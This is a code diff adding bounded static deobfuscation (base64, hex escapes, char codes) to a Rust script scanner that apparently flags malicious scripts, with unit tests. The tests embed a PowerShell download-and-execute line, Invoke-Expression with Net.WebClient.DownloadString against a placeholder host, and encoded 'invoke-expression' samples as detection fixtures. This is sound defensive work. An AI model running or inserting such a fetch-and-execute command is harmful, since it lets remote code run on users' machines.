@@ -13,6 +13,14 @@ use crate::indicator::{Indicator, IndicatorKind};
 
 const MAX_INTERPRETER_LENGTH: usize = 128;
 const MIN_ENCODED_RUN: usize = 256;
+/// Shortest encoded run worth decoding during deobfuscation.
+const MIN_DECODE_RUN: usize = 32;
+/// Total bytes of decoded text kept per file across all layers.
+const MAX_DEOBFUSCATED_BYTES: usize = 64 * 1024;
+/// Maximum characters produced by one char-code expression.
+const MAX_DECODED_CHARS: usize = 4096;
+/// Minimum decoded length before a layer is considered meaningful.
+const MIN_DECODED_LEN: usize = 8;
 
 const OBFUSCATION_PATTERNS: &[&str] = &[
     "invoke-expression",
@@ -187,6 +195,36 @@ pub(crate) fn analyze(header: &[u8], path: Option<&Path>) -> Option<ScriptAnalys
         ));
     }
 
+    // Static deobfuscation: decode bounded layers and feed them through the
+    // same indicator checks. Only one level is decoded and decoded text is
+    // never re-decoded, so pathological nesting cannot recurse.
+    for (encoding, decoded) in decoded_layers(&text) {
+        let decoded_lower = decoded.to_ascii_lowercase();
+        if let Some(needle) = first_contained(&decoded_lower, OBFUSCATION_PATTERNS) {
+            push_unique(
+                &mut indicators,
+                IndicatorKind::ScriptObfuscation,
+                format!("{encoding}-decoded layer contains '{needle}'"),
+            );
+        }
+        if let Some(needle) = first_contained(&decoded_lower, SUSPICIOUS_API_PATTERNS) {
+            push_unique(
+                &mut indicators,
+                IndicatorKind::ScriptSuspiciousApi,
+                format!("{encoding}-decoded layer references '{needle}'"),
+            );
+        }
+        if first_contained(&decoded_lower, DOWNLOAD_TOKENS).is_some()
+            && first_contained(&decoded_lower, EXECUTION_TOKENS).is_some()
+        {
+            push_unique(
+                &mut indicators,
+                IndicatorKind::ScriptDownloadExecute,
+                format!("{encoding}-decoded layer combines download and execution"),
+            );
+        }
+    }
+
     Some(ScriptAnalysis {
         info: ScriptInfo {
             language,
@@ -294,6 +332,158 @@ fn first_contained<'a>(text: &str, needles: &[&'a str]) -> Option<&'a str> {
     needles.iter().copied().find(|needle| text.contains(needle))
 }
 
+/// Adds an indicator unless one of the same kind already exists.
+fn push_unique(indicators: &mut Vec<Indicator>, kind: IndicatorKind, description: String) {
+    if !indicators.iter().any(|indicator| indicator.kind == kind) {
+        indicators.push(Indicator::new(kind, description));
+    }
+}
+
+/// Decodes bounded, best-effort obfuscation layers in `text`.
+///
+/// Supports base64 runs, `\xNN` escape sequences, and char-code expressions
+/// (`String.fromCharCode(...)` / `[char[]](...)`). Every result is capped by
+/// [`MAX_DEOBFUSCATED_BYTES`] in total and must look like printable text.
+fn decoded_layers(text: &str) -> Vec<(&'static str, String)> {
+    let mut layers = Vec::new();
+    let mut budget = MAX_DEOBFUSCATED_BYTES;
+
+    // Base64: decode every sufficiently long run within the budget.
+    let mut run = String::new();
+    for character in text.chars().chain(std::iter::once(' ')) {
+        if character.is_ascii_alphanumeric() || matches!(character, '+' | '/' | '=') {
+            run.push(character);
+            continue;
+        }
+        if run.len() >= MIN_DECODE_RUN
+            && budget > 0
+            && let Some(decoded) = decode_base64(&run)
+        {
+            let take = decoded.len().min(budget);
+            if let Ok(layer) = std::str::from_utf8(&decoded[..take])
+                && layer.len() >= MIN_DECODED_LEN
+                && is_mostly_printable(layer)
+            {
+                budget -= take;
+                layers.push(("base64", layer.to_string()));
+            }
+        }
+        run.clear();
+    }
+
+    if let Some(layer) = decode_hex_escapes(text)
+        && layer.len() <= budget
+    {
+        budget -= layer.len();
+        layers.push(("hex-escape", layer));
+    }
+
+    if let Some(layer) = decode_char_codes(text)
+        && layer.len() <= budget
+    {
+        layers.push(("char-code", layer));
+    }
+
+    layers
+}
+
+/// Decodes standard base64, ignoring padding. Returns `None` on bad input.
+fn decode_base64(input: &str) -> Option<Vec<u8>> {
+    let mut output = Vec::with_capacity(input.len() * 3 / 4);
+    let mut buffer = 0u32;
+    let mut bits = 0u32;
+    for byte in input.bytes() {
+        let value = match byte {
+            b'A'..=b'Z' => byte - b'A',
+            b'a'..=b'z' => byte - b'a' + 26,
+            b'0'..=b'9' => byte - b'0' + 52,
+            b'+' => 62,
+            b'/' => 63,
+            b'=' => break,
+            _ => return None,
+        } as u32;
+        buffer = (buffer << 6) | value;
+        bits += 6;
+        if bits >= 8 {
+            bits -= 8;
+            output.push((buffer >> bits) as u8);
+        }
+    }
+    Some(output)
+}
+
+/// Returns `true` when at least 85% of characters are printable text.
+fn is_mostly_printable(text: &str) -> bool {
+    let total = text.chars().count();
+    if total == 0 {
+        return false;
+    }
+    let printable = text
+        .chars()
+        .filter(|character| {
+            character.is_ascii_graphic() || matches!(character, ' ' | '\n' | '\r' | '\t')
+        })
+        .count();
+    printable * 100 >= total * 85
+}
+
+fn hex_value(byte: u8) -> Option<u8> {
+    match byte {
+        b'0'..=b'9' => Some(byte - b'0'),
+        b'a'..=b'f' => Some(byte - b'a' + 10),
+        b'A'..=b'F' => Some(byte - b'A' + 10),
+        _ => None,
+    }
+}
+
+/// Decodes consecutive `\xNN` escapes into text.
+fn decode_hex_escapes(text: &str) -> Option<String> {
+    let bytes = text.as_bytes();
+    let mut output = String::new();
+    let mut index = 0;
+    let mut decoded = 0;
+    while index + 3 < bytes.len() {
+        if bytes[index] == b'\\'
+            && matches!(bytes[index + 1], b'x' | b'X')
+            && let (Some(high), Some(low)) =
+                (hex_value(bytes[index + 2]), hex_value(bytes[index + 3]))
+        {
+            output.push((high * 16 + low) as char);
+            decoded += 1;
+            index += 4;
+            continue;
+        }
+        index += 1;
+    }
+    (decoded >= MIN_DECODED_LEN).then_some(output)
+}
+
+/// Decodes `String.fromCharCode(...)` / `[char[]](...)` expressions.
+fn decode_char_codes(text: &str) -> Option<String> {
+    let lower = text.to_ascii_lowercase();
+    let (start, _) = ["fromcharcode(", "[char[]]("].iter().find_map(|marker| {
+        lower
+            .find(marker)
+            .map(|index| (index + marker.len(), *marker))
+    })?;
+    let rest = &text[start..];
+    let end = rest.find(')')?;
+    let mut output = String::new();
+    for part in rest[..end].split(',') {
+        if output.chars().count() >= MAX_DECODED_CHARS {
+            break;
+        }
+        let part = part.trim();
+        let value = if let Some(hex) = part.strip_prefix("0x") {
+            u32::from_str_radix(hex, 16).ok()?
+        } else {
+            part.parse::<u32>().ok()?
+        };
+        output.push(char::from_u32(value)?);
+    }
+    (output.chars().count() >= MIN_DECODED_LEN).then_some(output)
+}
+
 fn longest_base64_run(text: &str) -> usize {
     let mut longest = 0;
     let mut current = 0;
@@ -377,5 +567,99 @@ Invoke-Expression $data"#;
     fn base64_run_length_is_bounded_by_separators() {
         assert_eq!(longest_base64_run("abc def"), 3);
         assert_eq!(longest_base64_run("AA+/=="), 6);
+    }
+
+    fn base64_encode(input: &str) -> String {
+        const ALPHABET: &[u8; 64] =
+            b"ABCDEFGHIJKLMNOPQRSTUVWXYZabcdefghijklmnopqrstuvwxyz0123456789+/";
+        let bytes = input.as_bytes();
+        let mut output = String::new();
+        for chunk in bytes.chunks(3) {
+            let b = [
+                chunk[0],
+                chunk.get(1).copied().unwrap_or(0),
+                chunk.get(2).copied().unwrap_or(0),
+            ];
+            let triple = (u32::from(b[0]) << 16) | (u32::from(b[1]) << 8) | u32::from(b[2]);
+            output.push(ALPHABET[(triple >> 18) as usize & 63] as char);
+            output.push(ALPHABET[(triple >> 12) as usize & 63] as char);
+            output.push(if chunk.len() > 1 {
+                ALPHABET[(triple >> 6) as usize & 63] as char
+            } else {
+                '='
+            });
+            output.push(if chunk.len() > 2 {
+                ALPHABET[triple as usize & 63] as char
+            } else {
+                '='
+            });
+        }
+        output
+    }
+
+    #[test]
+    fn base64_layer_feeds_existing_indicators() {
+        let payload = "Invoke-Expression (New-Object Net.WebClient).DownloadString('http://example.invalid/x')";
+        let encoded = base64_encode(payload);
+        let content = format!(
+            "$cmd = [Text.Encoding]::UTF8.GetString([Convert]::FromBase64String('{encoded}'))\nWrite-Host $cmd"
+        );
+        let analysis = analyze(content.as_bytes(), Some(Path::new("loader.ps1"))).unwrap();
+        let kinds: Vec<IndicatorKind> = analysis.indicators.iter().map(|i| i.kind).collect();
+        assert!(kinds.contains(&IndicatorKind::ScriptSuspiciousApi));
+        assert!(kinds.contains(&IndicatorKind::ScriptDownloadExecute));
+        assert!(
+            analysis
+                .indicators
+                .iter()
+                .any(|indicator| indicator.description.contains("base64-decoded layer"))
+        );
+    }
+
+    #[test]
+    fn hex_escape_layer_feeds_existing_indicators() {
+        // "invoke-expression" as \xNN escapes; no direct obfuscation token.
+        let hex = "invoke-expression"
+            .bytes()
+            .map(|byte| format!("\\x{byte:02x}"))
+            .collect::<String>();
+        let content = format!("$s = \"{hex}\"\n& $s");
+        let analysis = analyze(content.as_bytes(), Some(Path::new("loader.ps1"))).unwrap();
+        assert!(analysis.indicators.iter().any(|indicator| indicator.kind
+            == IndicatorKind::ScriptObfuscation
+            && indicator.description.contains("hex-escape-decoded layer")));
+    }
+
+    #[test]
+    fn char_code_layer_feeds_existing_indicators() {
+        let codes = "invoke-expression"
+            .chars()
+            .map(|character| (character as u32).to_string())
+            .collect::<Vec<_>>()
+            .join(",");
+        let content = format!("$c = [char[]]({codes})\n& (-join $c)");
+        let analysis = analyze(content.as_bytes(), Some(Path::new("loader.ps1"))).unwrap();
+        assert!(analysis.indicators.iter().any(|indicator| indicator.kind
+            == IndicatorKind::ScriptObfuscation
+            && indicator.description.contains("char-code-decoded layer")));
+    }
+
+    #[test]
+    fn deobfuscation_output_is_bounded() {
+        let big = format!("$x = '{}'", "QUJD".repeat(200_000));
+        let layers = super::decoded_layers(&big);
+        let total: usize = layers.iter().map(|(_, text)| text.len()).sum();
+        assert!(total <= super::MAX_DEOBFUSCATED_BYTES, "total {total}");
+    }
+
+    #[test]
+    fn prose_mentioning_encodings_is_not_a_script() {
+        assert!(
+            analyze(
+                b"The docs explain String.fromCharCode(65, 66) and base64.",
+                None
+            )
+            .is_none()
+        );
     }
 }
